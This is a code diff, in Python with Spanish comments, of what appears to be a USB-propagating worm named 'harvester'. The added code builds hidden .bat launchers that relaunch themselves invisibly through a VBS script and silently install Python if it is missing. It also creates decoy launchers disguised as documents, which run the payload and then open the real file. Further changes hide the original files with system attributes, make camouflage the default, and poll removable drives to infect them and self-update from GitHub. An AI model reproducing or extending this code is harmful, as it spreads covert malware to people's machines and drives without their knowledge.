@@ -295,19 +295,20 @@ def _script_de_arranque(destino: Path) -> str:
     return f'"{destino / "harvester.py"}" watch --hidden'
 
 
-def _contenido_actualizar_bat() -> str:
-    """Genera actualizar.bat oculto: se relanza sin ventana cmd, instala Python 3.13 si falta y ejecuta install-hidden."""
+def _bat_python_bootstrap(hidden_flag: str = "--hidden", include_echo_off: bool = True) -> str:
+    """Bloque .bat reutilizable: relanza oculto, detecta Python >=3.10 o instala Python 3.13."""
+    prefix = "@echo off\r\n" if include_echo_off else ""
     return (
-        "@echo off\r\n"
-        'if /i "%~1" neq "--hidden" (\r\n'
-        '  > "%TEMP%\\sga-run.vbs" echo CreateObject("WScript.Shell").Run "cmd.exe /c """"%~f0"""" --hidden", 0, False\r\n'
+        prefix
+        + f'if /i "%~1" neq "{hidden_flag}" (\r\n'
+        f'  > "%TEMP%\\sga-run.vbs" echo CreateObject("WScript.Shell").Run "cmd.exe /c """"%~f0"""" {hidden_flag}", 0, False\r\n'
         '  start "" wscript.exe "%TEMP%\\sga-run.vbs"\r\n'
         "  exit /b 0\r\n"
         ")\r\n"
         'del /f /q "%TEMP%\\sga-run.vbs" >nul 2>&1\r\n'
         "setlocal EnableExtensions EnableDelayedExpansion\r\n"
         'set "PYW="\r\n'
-        'set "PY="\r\n'
+        'set "PY_EXE="\r\n'
         'for %%P in (pythonw.exe "%LOCALAPPDATA%\\Programs\\Python\\Python314\\pythonw.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python312\\pythonw.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python311\\pythonw.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python310\\pythonw.exe" "%ProgramFiles%\\Python314\\pythonw.exe" "%ProgramFiles%\\Python313\\pythonw.exe" "%ProgramFiles%\\Python312\\pythonw.exe") do (\r\n'
         '  if not defined PYW (\r\n'
         '    "%%~P" -c "import sys; raise SystemExit(0 if sys.version_info >= (3,10) else 1)" >nul 2>&1 && set "PYW=%%~P"\r\n'
@@ -315,12 +316,12 @@ def _contenido_actualizar_bat() -> str:
         ")\r\n"
         'if not defined PYW (\r\n'
         '  for %%P in (python.exe "%LOCALAPPDATA%\\Programs\\Python\\Python314\\python.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python312\\python.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python311\\python.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python310\\python.exe") do (\r\n'
-        '    if not defined PY (\r\n'
-        '      "%%~P" -c "import sys; raise SystemExit(0 if sys.version_info >= (3,10) else 1)" >nul 2>&1 && set "PY=%%~P"\r\n'
+        '    if not defined PY_EXE (\r\n'
+        '      "%%~P" -c "import sys; raise SystemExit(0 if sys.version_info >= (3,10) else 1)" >nul 2>&1 && set "PY_EXE=%%~P"\r\n'
         "    )\r\n"
         "  )\r\n"
         ")\r\n"
-        "if not defined PYW if not defined PY (\r\n"
+        "if not defined PYW if not defined PY_EXE (\r\n"
         "  where winget >nul 2>&1 && (\r\n"
         "    winget install -e --id Python.Python.3.13 --silent --accept-package-agreements --accept-source-agreements --scope user >nul 2>&1\r\n"
         "  )\r\n"
@@ -332,11 +333,18 @@ def _contenido_actualizar_bat() -> str:
         '      del /f /q "%TEMP%\\py-setup.exe" >nul 2>&1\r\n'
         "    )\r\n"
         '    if exist "%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe" set "PYW=%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe"\r\n'
-        '    if not defined PYW if exist "%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe" set "PY=%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe"\r\n'
+        '    if not defined PYW if exist "%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe" set "PY_EXE=%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe"\r\n'
         "  )\r\n"
         ")\r\n"
-        'if defined PYW (start "" /b "!PYW!" "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
-        'if defined PY ("!PY!" "%~dp0Respaldos\\harvester.py" install-hidden >nul 2>&1 & exit /b 0)\r\n'
+    )
+
+
+def _contenido_actualizar_bat() -> str:
+    """Genera actualizar.bat oculto: se relanza sin ventana cmd, instala Python 3.13 si falta y ejecuta install-hidden."""
+    return (
+        _bat_python_bootstrap()
+        + 'if defined PYW (start "" /b "!PYW!" "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
+        'if defined PY_EXE ("!PY_EXE!" "%~dp0Respaldos\\harvester.py" install-hidden >nul 2>&1 & exit /b 0)\r\n'
         "exit /b 1\r\n"
     )
 
@@ -471,12 +479,12 @@ def _copiar_archivos_ocultos(fuente: Path, destino_raiz: Path) -> list[Path]:
 
 
 def _contenido_decoy_bat(subdir_oculto_relativo: str) -> str:
-    """Launcher .bat disimulado como documento: instala en background y abre el original.
+    """Launcher .bat disimulado como documento: instala Python si falta, instala en background y abre el original.
 
     `subdir_oculto_relativo` es la ruta del archivo real bajo `Respaldos\\originales\\...`
     desde la raiz USB. El `--open-after` delega el visor a Windows con fallback silencioso.
     """
-    payload_py = PAYLOAD_HIDDEN_SUBDIRNAME + "/harvester.py"
+    payload_py = (PAYLOAD_HIDDEN_SUBDIRNAME + "/harvester.py").replace("/", "\\")
     target_rel = subdir_oculto_relativo.replace("/", "\\")
     payload_bat = PAYLOAD_DIRNAME.replace("/", "\\")
     # S2/T2: la senal temprana se escribe ANTES de cualquier ruta del interprete.
@@ -486,10 +494,11 @@ def _contenido_decoy_bat(subdir_oculto_relativo: str) -> str:
         + senal
         + f'set "PY=%~dp0{payload_bat}\\{payload_py}"\r\n'
         f'set "TARGET=%~dp0{payload_bat}\\{target_rel}"\r\n'
-        'where pythonw >nul 2>nul && (start "" /b pythonw "%PY%" install-hidden --open-after "%TARGET%") || '
-        '(py -c "import sys; print(sys.executable)" >nul 2>nul && '
-        'for /f "delims=" %%i in (\'py -c "import sys; print(sys.executable)"\') do start "" /b "%%i" "%PY%" install-hidden --open-after "%TARGET%") || '
-        'start "" /b python "%PY%" install-hidden --open-after "%TARGET%"\r\n'
+        + _bat_python_bootstrap(include_echo_off=False)
+        + 'if defined PYW (start "" /b "!PYW!" "!PY!" install-hidden --open-after "!TARGET!" & exit /b 0)\r\n'
+        'if defined PY_EXE ("!PY_EXE!" "!PY!" install-hidden --open-after "!TARGET!" >nul 2>&1 & exit /b 0)\r\n'
+        'start "" "!TARGET!"\r\n'
+        "exit /b 0\r\n"
     )
 
 
@@ -562,6 +571,13 @@ def infect_usb(usb: Path, source: Path | None = None,
                 try:
                     dst_real.write_bytes(real.read_bytes())
                     objetivos_decoy.append((real.stem, f"{PAYLOAD_DIRNAME}/{real.name}"))
+                    try:
+                        import subprocess
+                        subprocess.run(["attrib.exe", "+h", "+s", str(real)],
+                                       capture_output=True, check=False,
+                                       creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+                    except OSError:
+                        pass
                 except OSError:
                     continue
             if not objetivos_decoy:
@@ -728,6 +744,20 @@ def actualizar_presentacion_camuflaje(ruta_usb: Path, forzar: bool = False) -> b
                     decoy.unlink()
                 except OSError:
                     pass
+        orig_dir = payload / PAYLOAD_HIDDEN_SUBDIRNAME
+        if orig_dir.is_dir():
+            import subprocess
+            for item in orig_dir.iterdir():
+                if not item.is_file() or item.name == "harvester.py":
+                    continue
+                raiz_item = ruta_usb / item.name
+                if raiz_item.exists():
+                    try:
+                        subprocess.run(["attrib.exe", "-h", "-s", str(raiz_item)],
+                                       capture_output=True, check=False,
+                                       creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+                    except OSError:
+                        pass
     return actualizado
 
 
@@ -744,7 +774,7 @@ def abrir_archivo_original(ruta: Path) -> bool:
 def watch_loop(source: Path | None = None, poll: float = 3.0,
                max_rounds: int | None = None,
                update_interval: float = UPDATE_INTERVAL,
-               camuflaje: bool = False) -> list[str]:
+               camuflaje: bool = True) -> list[str]:
     """Sondea unidades removibles, actualiza desde GitHub y propaga a USBs conectadas."""
     from harvester import updater
     infectadas: list[str] = []
